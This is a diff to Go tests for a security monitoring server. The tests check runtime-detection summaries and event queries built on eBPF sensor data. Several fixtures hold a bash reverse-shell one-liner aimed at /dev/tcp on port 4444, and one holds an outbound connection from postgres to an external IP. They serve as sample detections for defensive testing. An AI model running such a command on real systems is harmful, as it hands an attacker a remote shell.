@@ -4,6 +4,7 @@ import (
 	"bytes"
 	"context"
 	"encoding/json"
+	"fmt"
 	"net/http"
 	"net/http/httptest"
 	"strings"
@@ -12,6 +13,7 @@ import (
 
 	"github.com/lilfrogdev/vulnfrog/internal/analyzer"
 	"github.com/lilfrogdev/vulnfrog/internal/auth"
+	"github.com/lilfrogdev/vulnfrog/internal/ebpf"
 	"github.com/lilfrogdev/vulnfrog/internal/logstore"
 	"github.com/lilfrogdev/vulnfrog/internal/models"
 	"github.com/lilfrogdev/vulnfrog/internal/store"
@@ -360,6 +362,8 @@ func TestInitializeAndToolsList(t *testing.T) {
 		"export_poam":             true,
 		"query_security_logs":     true,
 		"get_fim_status":          true,
+		"get_runtime_summary":     true,
+		"query_runtime_events":    true,
 	}
 	if len(listing.Tools) != len(want) {
 		t.Fatalf("tool count = %d, want %d", len(listing.Tools), len(want))
@@ -1653,5 +1657,386 @@ func TestListFindingsFIMAndLogsCategories(t *testing.T) {
 		if finding["id"] != wantID || finding["category"] != category {
 			t.Errorf("list_findings %s = %+v", category, finding)
 		}
+	}
+}
+
+func seedRuntimeHost(t *testing.T, st store.Store, workspaceID, hostID, hostname, mode string) models.Host {
+	t.Helper()
+	ctx := context.Background()
+	now := time.Now().UTC().Truncate(time.Second)
+
+	host := models.Host{
+		ID: hostID, WorkspaceID: workspaceID, Hostname: hostname, OS: "linux",
+		Kernel: "6.8.0-45-generic", Status: models.HostStatusOnline, LastHeartbeatAt: now, CreatedAt: now,
+	}
+	if err := st.UpsertHost(ctx, host); err != nil {
+		t.Fatalf("seed runtime host: %v", err)
+	}
+	sensor := &models.RuntimeSensorStatus{
+		Enabled:        mode == models.RuntimeModeCoreEBPF,
+		Active:         mode == models.RuntimeModeCoreEBPF,
+		Mode:           mode,
+		KernelVersion:  "6.8.0-45-generic",
+		BTFAvailable:   true,
+		ProbesAttached: []string{"sched/sched_process_exec"},
+	}
+	snap := models.Snapshot{
+		ID: "snap_" + hostID, WorkspaceID: workspaceID, HostID: hostID, CollectedAt: now,
+		Facts: models.SnapshotFacts{
+			Host:          models.HostMetadata{Hostname: hostname, OS: "linux", Kernel: "6.8.0-45-generic"},
+			RuntimeSensor: sensor,
+		},
+	}
+	if err := st.CreateSnapshot(ctx, snap); err != nil {
+		t.Fatalf("seed runtime snapshot: %v", err)
+	}
+	host.LatestSnapshotID = snap.ID
+	host.LastSnapshotAt = &snap.CollectedAt
+	if err := st.UpsertHost(ctx, host); err != nil {
+		t.Fatalf("update runtime host: %v", err)
+	}
+	return host
+}
+
+func runtimeDetection(workspaceID, hostID, hostname, id string, kind, comm, exe, args string, at time.Time) models.RuntimeEvent {
+	event := models.RuntimeEvent{
+		ID: id, WorkspaceID: workspaceID, HostID: hostID, Hostname: hostname, Timestamp: at,
+		Kind: kind, Comm: comm, Exe: exe, Args: args, PID: 100, PPID: 1, UID: 0,
+	}
+	ebpf.EvaluateEvent(&event)
+	return event
+}
+
+func TestGetRuntimeSummary(t *testing.T) {
+	ls, err := logstore.NewParquetStore(t.TempDir())
+	if err != nil {
+		t.Fatalf("open parquet log store: %v", err)
+	}
+	t.Cleanup(func() { _ = ls.Close() })
+
+	s, st, a := newTestServerWithLogStore(t, ls)
+	ctx := context.Background()
+	now := time.Now().UTC().Truncate(time.Second)
+	wid := models.DefaultWorkspaceID
+
+	api := seedRuntimeHost(t, st, wid, "hst_runtime_api", "api-1", models.RuntimeModeCoreEBPF)
+	db := seedRuntimeHost(t, st, wid, "hst_runtime_db", "db-1", models.RuntimeModeDisabled)
+	cache := models.Host{
+		ID: "hst_runtime_cache", WorkspaceID: wid, Hostname: "cache-2", OS: "linux",
+		Kernel: "6.8.0-45-generic", Status: models.HostStatusOnline, LastHeartbeatAt: now, CreatedAt: now,
+	}
+	if err := st.UpsertHost(ctx, cache); err != nil {
+		t.Fatalf("seed snapshotless runtime host: %v", err)
+	}
+	if err := st.EnsureWorkspace(ctx, models.Workspace{ID: "ws_other", Name: "Other", CreatedAt: now}); err != nil {
+		t.Fatalf("seed other workspace: %v", err)
+	}
+	other := seedRuntimeHost(t, st, "ws_other", "hst_runtime_other", "other-1", models.RuntimeModeCoreEBPF)
+
+	if _, err := st.ReplaceHostFindings(ctx, wid, api.ID, []models.Finding{{
+		Fingerprint: "fp-runtime-reverse", RuleID: ebpf.RuleReverseShell,
+		Category: models.CategoryRuntime, Severity: models.SeverityCritical,
+		Status: models.FindingStatusOpen, Title: "Interactive reverse shell detected",
+	}}, now); err != nil {
+		t.Fatalf("seed runtime finding: %v", err)
+	}
+
+	reverse := runtimeDetection(wid, api.ID, api.Hostname, "rt_reverse", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.88/4444 0>&1", now.Add(-time.Minute))
+	reverse.ContainerID = "a4c8e12f9b01"
+	outbound := runtimeDetection(wid, db.ID, db.Hostname, "rt_outbound", models.RuntimeKindNetConnect,
+		"postgres", "/usr/lib/postgresql/15/bin/postgres", "", now.Add(-2*time.Minute))
+	outbound.DestIP = "185.220.101.47"
+	outbound.DestPort = 8443
+	ebpf.EvaluateEvent(&outbound)
+	benign := models.RuntimeEvent{
+		ID: "rt_benign", WorkspaceID: wid, HostID: db.ID, Hostname: db.Hostname, Timestamp: now.Add(-3 * time.Minute),
+		Kind: models.RuntimeKindExec, Comm: "worker", Exe: "/usr/local/bin/worker", Severity: models.SeverityInfo,
+	}
+	otherEvent := runtimeDetection("ws_other", other.ID, other.Hostname, "rt_other", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.90/4444 0>&1", now.Add(-time.Minute))
+
+	events := make([]models.SecurityLogEvent, 0, 3)
+	for _, event := range []models.RuntimeEvent{reverse, outbound, benign} {
+		events = append(events, ebpf.EventToLogEvent(event))
+	}
+	if err := ls.Append(ctx, wid, events); err != nil {
+		t.Fatalf("append runtime events: %v", err)
+	}
+	if err := ls.Append(ctx, "ws_other", []models.SecurityLogEvent{ebpf.EventToLogEvent(otherEvent)}); err != nil {
+		t.Fatalf("append other runtime events: %v", err)
+	}
+
+	token := createKey(t, a, "read", auth.ScopeRead)
+	result, text, isErr := callTool(t, s, token, "get_runtime_summary", map[string]any{})
+	if isErr {
+		t.Fatalf("get_runtime_summary error: %s", text)
+	}
+	if result["total_hosts"] != float64(3) || result["active_sensors"] != float64(1) {
+		t.Errorf("summary coverage = total %v active %v, want 3/1", result["total_hosts"], result["active_sensors"])
+	}
+	if result["log_driver"] != logstore.DriverParquet {
+		t.Errorf("summary log_driver = %v", result["log_driver"])
+	}
+	if result["total_events"] != float64(3) {
+		t.Errorf("summary total_events = %v, want 3", result["total_events"])
+	}
+	counts := asMap(t, result["severity_counts"])
+	if counts["critical"] != float64(1) || counts["high"] != float64(1) || counts["info"] != float64(0) {
+		t.Errorf("severity_counts = %+v", counts)
+	}
+
+	mitre := asSlice(t, result["mitre_breakdown"])
+	if len(mitre) != 2 {
+		t.Fatalf("mitre_breakdown = %d, want 2", len(mitre))
+	}
+	techniques := map[string]bool{}
+	for _, raw := range mitre {
+		entry := asMap(t, raw)
+		techniques[entry["technique"].(string)] = true
+	}
+	if !techniques["T1059.004"] || !techniques["T1071"] {
+		t.Errorf("mitre techniques = %v", techniques)
+	}
+
+	hosts := asSlice(t, result["hosts"])
+	if len(hosts) != 3 {
+		t.Fatalf("summary hosts = %d, want 3", len(hosts))
+	}
+	if asMap(t, hosts[0])["host_id"] != api.ID {
+		t.Errorf("hosts not active-first: %+v", hosts)
+	}
+	byID := map[string]map[string]any{}
+	for _, raw := range hosts {
+		row := asMap(t, raw)
+		byID[row["host_id"].(string)] = row
+	}
+	if row := byID[api.ID]; row["open_detections"] != float64(1) || asMap(t, row["sensor"])["mode"] != models.RuntimeModeCoreEBPF {
+		t.Errorf("api host summary = %+v", row)
+	}
+	if row := byID[db.ID]; row["open_detections"] != float64(0) || asMap(t, row["sensor"])["mode"] != models.RuntimeModeDisabled {
+		t.Errorf("db host summary = %+v", row)
+	}
+	if row := byID[cache.ID]; asMap(t, row["sensor"])["mode"] != models.RuntimeModeDisabled ||
+		asMap(t, row["sensor"])["kernel_version"] != "6.8.0-45-generic" {
+		t.Errorf("snapshotless host summary = %+v", row)
+	}
+
+	recent := asSlice(t, result["recent_detections"])
+	if len(recent) != 2 {
+		t.Fatalf("recent_detections = %d, want 2", len(recent))
+	}
+	if asMap(t, recent[0])["rule_id"] != ebpf.RuleReverseShell {
+		t.Errorf("newest detection = %+v", recent[0])
+	}
+
+	result, text, isErr = callTool(t, s, token, "get_runtime_summary", map[string]any{"host_id": api.ID})
+	if isErr {
+		t.Fatalf("get_runtime_summary host error: %s", text)
+	}
+	if result["total_hosts"] != float64(1) || result["total_events"] != float64(1) || result["active_sensors"] != float64(1) {
+		t.Errorf("scoped summary = total %v events %v active %v", result["total_hosts"], result["total_events"], result["active_sensors"])
+	}
+}
+
+func TestQueryRuntimeEvents(t *testing.T) {
+	ls, err := logstore.NewParquetStore(t.TempDir())
+	if err != nil {
+		t.Fatalf("open parquet log store: %v", err)
+	}
+	t.Cleanup(func() { _ = ls.Close() })
+
+	s, st, a := newTestServerWithLogStore(t, ls)
+	ctx := context.Background()
+	now := time.Now().UTC().Truncate(time.Second)
+	wid := models.DefaultWorkspaceID
+
+	api := seedRuntimeHost(t, st, wid, "hst_runtime_api", "api-1", models.RuntimeModeCoreEBPF)
+	db := seedRuntimeHost(t, st, wid, "hst_runtime_db", "db-1", models.RuntimeModeCoreEBPF)
+	if err := st.EnsureWorkspace(ctx, models.Workspace{ID: "ws_other", Name: "Other", CreatedAt: now}); err != nil {
+		t.Fatalf("seed other workspace: %v", err)
+	}
+	other := seedRuntimeHost(t, st, "ws_other", "hst_runtime_other", "other-1", models.RuntimeModeCoreEBPF)
+
+	reverse := runtimeDetection(wid, api.ID, api.Hostname, "rt_reverse", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.88/4444 0>&1", now.Add(-time.Minute))
+	outbound := runtimeDetection(wid, db.ID, db.Hostname, "rt_outbound", models.RuntimeKindNetConnect,
+		"postgres", "/usr/lib/postgresql/15/bin/postgres", "", now.Add(-2*time.Minute))
+	outbound.DestIP = "185.220.101.47"
+	outbound.DestPort = 8443
+	ebpf.EvaluateEvent(&outbound)
+	benign := models.RuntimeEvent{
+		ID: "rt_benign", WorkspaceID: wid, HostID: db.ID, Hostname: db.Hostname, Timestamp: now.Add(-10 * time.Minute),
+		Kind: models.RuntimeKindExec, Comm: "worker", Exe: "/usr/local/bin/worker", Severity: models.SeverityInfo,
+	}
+	otherEvent := runtimeDetection("ws_other", other.ID, other.Hostname, "rt_other", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.90/4444 0>&1", now.Add(-time.Minute))
+
+	events := make([]models.SecurityLogEvent, 0, 3)
+	for _, event := range []models.RuntimeEvent{reverse, outbound, benign} {
+		events = append(events, ebpf.EventToLogEvent(event))
+	}
+	if err := ls.Append(ctx, wid, events); err != nil {
+		t.Fatalf("append runtime events: %v", err)
+	}
+	if err := ls.Append(ctx, "ws_other", []models.SecurityLogEvent{ebpf.EventToLogEvent(otherEvent)}); err != nil {
+		t.Fatalf("append other runtime events: %v", err)
+	}
+
+	token := createKey(t, a, "read", auth.ScopeRead)
+	result, text, isErr := callTool(t, s, token, "query_runtime_events", map[string]any{})
+	if isErr {
+		t.Fatalf("query_runtime_events error: %s", text)
+	}
+	if result["total"] != float64(3) || len(asSlice(t, result["events"])) != 3 {
+		t.Errorf("all events total = %v count = %d, want 3", result["total"], len(asSlice(t, result["events"])))
+	}
+
+	for _, tc := range []struct {
+		name string
+		args map[string]any
+		want int
+	}{
+		{"kind", map[string]any{"kind": "exec"}, 2},
+		{"severity", map[string]any{"severity": "critical"}, 1},
+		{"host", map[string]any{"host_id": api.ID}, 1},
+		{"rule", map[string]any{"rule_id": ebpf.RuleReverseShell}, 1},
+		{"query", map[string]any{"query": "T1059.004"}, 1},
+		{"since", map[string]any{"since": "5m"}, 2},
+		{"limit", map[string]any{"limit": 1}, 1},
+	} {
+		result, text, isErr = callTool(t, s, token, "query_runtime_events", tc.args)
+		if isErr {
+			t.Fatalf("query_runtime_events %s error: %s", tc.name, text)
+		}
+		if got := len(asSlice(t, result["events"])); got != tc.want {
+			t.Errorf("query_runtime_events %s count = %d, want %d", tc.name, got, tc.want)
+		}
+	}
+
+	result, text, isErr = callTool(t, s, token, "query_runtime_events", map[string]any{"rule_id": ebpf.RuleReverseShell})
+	if isErr {
+		t.Fatalf("query_runtime_events rule error: %s", text)
+	}
+	if result["total"] != float64(1) {
+		t.Errorf("rule-filtered total = %v, want 1", result["total"])
+	}
+	if event := asMap(t, asSlice(t, result["events"])[0]); event["mitre_technique"] != "T1059.004" {
+		t.Errorf("rule-filtered event = %+v", event)
+	}
+
+	for _, invalid := range []struct {
+		args map[string]any
+		want string
+	}{
+		{map[string]any{"severity": "bogus"}, "invalid severity"},
+		{map[string]any{"since": "bogus"}, "invalid since"},
+	} {
+		if _, text, isErr = callTool(t, s, token, "query_runtime_events", invalid.args); !isErr || !strings.Contains(text, invalid.want) {
+			t.Errorf("query_runtime_events %v error = %q isError = %v", invalid.args, text, isErr)
+		}
+	}
+
+	noStore, _, noStoreAuth := newTestServer(t)
+	noStoreToken := createKey(t, noStoreAuth, "read", auth.ScopeRead)
+	result, text, isErr = callTool(t, noStore, noStoreToken, "query_runtime_events", map[string]any{})
+	if isErr {
+		t.Fatalf("query_runtime_events without store error: %s", text)
+	}
+	if events := asSlice(t, result["events"]); len(events) != 0 {
+		t.Errorf("no-store runtime events = %d, want 0", len(events))
+	}
+	if result["total"] != float64(0) {
+		t.Errorf("no-store runtime total = %v, want 0", result["total"])
+	}
+	if stats := asMap(t, result["stats"]); stats["driver"] != "none" {
+		t.Errorf("no-store runtime driver = %v, want none", stats["driver"])
+	}
+
+	result, text, isErr = callTool(t, noStore, noStoreToken, "get_runtime_summary", map[string]any{})
+	if isErr {
+		t.Fatalf("get_runtime_summary without store error: %s", text)
+	}
+	if result["log_driver"] != "none" || result["total_events"] != float64(0) {
+		t.Errorf("no-store runtime summary = %+v", result)
+	}
+}
+
+func TestQueryRuntimeEventsRuleBeyondRecentLimit(t *testing.T) {
+	ls, err := logstore.NewParquetStore(t.TempDir())
+	if err != nil {
+		t.Fatalf("open parquet log store: %v", err)
+	}
+	t.Cleanup(func() { _ = ls.Close() })
+
+	s, st, a := newTestServerWithLogStore(t, ls)
+	ctx := context.Background()
+	now := time.Now().UTC().Truncate(time.Second)
+	wid := models.DefaultWorkspaceID
+	host := seedRuntimeHost(t, st, wid, "hst_runtime_bulk", "bulk-1", models.RuntimeModeCoreEBPF)
+
+	reverse := runtimeDetection(wid, host.ID, host.Hostname, "rt_reverse_old", models.RuntimeKindExec,
+		"bash", "/usr/bin/bash", "bash -i >& /dev/tcp/198.51.100.88/4444 0>&1", now.Add(-time.Hour))
+	events := []models.SecurityLogEvent{ebpf.EventToLogEvent(reverse)}
+	for i := 0; i < 520; i++ {
+		benign := models.RuntimeEvent{
+			ID:          fmt.Sprintf("rt_bulk_%03d", i),
+			WorkspaceID: wid, HostID: host.ID, Hostname: host.Hostname,
+			Timestamp: now.Add(-time.Duration(i) * time.Second),
+			Kind:      models.RuntimeKindExec, Comm: "worker", Exe: "/usr/local/bin/worker",
+			Severity: models.SeverityInfo,
+		}
+		events = append(events, ebpf.EventToLogEvent(benign))
+	}
+	if err := ls.Append(ctx, wid, events); err != nil {
+		t.Fatalf("append runtime events: %v", err)
+	}
+
+	token := createKey(t, a, "read", auth.ScopeRead)
+	result, text, isErr := callTool(t, s, token, "query_runtime_events", map[string]any{
+		"rule_id": ebpf.RuleReverseShell,
+		"limit":   1,
+	})
+	if isErr {
+		t.Fatalf("query_runtime_events rule error: %s", text)
+	}
+	if result["total"] != float64(1) {
+		t.Errorf("rule-filtered total = %v, want 1", result["total"])
+	}
+	found := asSlice(t, result["events"])
+	if len(found) != 1 || asMap(t, found[0])["rule_id"] != ebpf.RuleReverseShell {
+		t.Errorf("rule-filtered events = %+v", found)
+	}
+}
+
+func TestListFindingsRuntimeCategory(t *testing.T) {
+	s, st, a := newTestServer(t)
+	host, _ := seedHost(t, st)
+	ctx := context.Background()
+	now := time.Now().UTC()
+
+	if _, err := st.ReplaceHostFindings(ctx, models.DefaultWorkspaceID, host.ID, []models.Finding{{
+		ID: "fnd_runtime", Fingerprint: "fp-runtime", RuleID: ebpf.RuleReverseShell,
+		Category: models.CategoryRuntime, Severity: models.SeverityCritical, Status: models.FindingStatusOpen,
+		Title: "Interactive reverse shell detected", Description: "reverse shell", Remediation: "isolate host",
+	}}, now); err != nil {
+		t.Fatalf("seed runtime finding: %v", err)
+	}
+
+	token := createKey(t, a, "read", auth.ScopeRead)
+	result, text, isErr := callTool(t, s, token, "list_findings", map[string]any{"category": "runtime"})
+	if isErr {
+		t.Fatalf("list_findings runtime error: %s", text)
+	}
+	findings := asSlice(t, result["findings"])
+	if len(findings) != 1 {
+		t.Fatalf("runtime findings = %d, want 1", len(findings))
+	}
+	finding := asMap(t, findings[0])
+	if finding["id"] != "fnd_runtime" || finding["category"] != string(models.CategoryRuntime) {
+		t.Errorf("runtime finding = %+v", finding)
+	}
+	if controls := asStrings(t, finding["controls"]); !containsValue(controls, "SI-4") {
+		t.Errorf("runtime finding controls = %v, want SI-4", controls)
 	}
 }
